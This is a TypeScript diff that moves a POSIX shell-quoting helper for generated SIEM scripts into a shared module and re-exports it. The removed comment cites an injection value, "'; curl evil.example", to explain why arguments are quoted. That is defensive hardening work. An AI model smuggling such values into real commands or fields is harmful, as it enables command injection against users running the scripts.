@@ -38,6 +38,9 @@
 
 import { randomTimeBuckets, perBucketCap, type SamplingBucket } from '../_sampling.js';
 import { parseWindowMs } from '../index.js';
+import { shQuote } from '../../shell-quote.js';
+
+export { shArg, shName, shQuote } from '../../shell-quote.js';
 
 /** SIEMs with an export-plan emitter. The rest are listed as follow-ups. */
 export const EXPORT_PLAN_SIEMS = [
@@ -109,19 +112,6 @@ export interface SamplePlan {
    */
   pocFromLocalArgs: Record<string, unknown>;
   notes: string[];
-}
-
-/**
- * Quote a value for POSIX shell single-quoting.
- *
- * Every tool argument that reaches a rendered script goes through here. A
- * scope of `'; curl evil.example` is then a log-group name that matches
- * nothing, which is the correct outcome — the emitted script is text the user
- * reads before running, and a value that could rewrite the script's structure
- * would defeat the reading.
- */
-export function shQuote(value: string): string {
-  return `'${value.replace(/'/g, `'\\''`)}'`;
 }
 
 /** Strip a value down to something safe to use as a filename stem. */
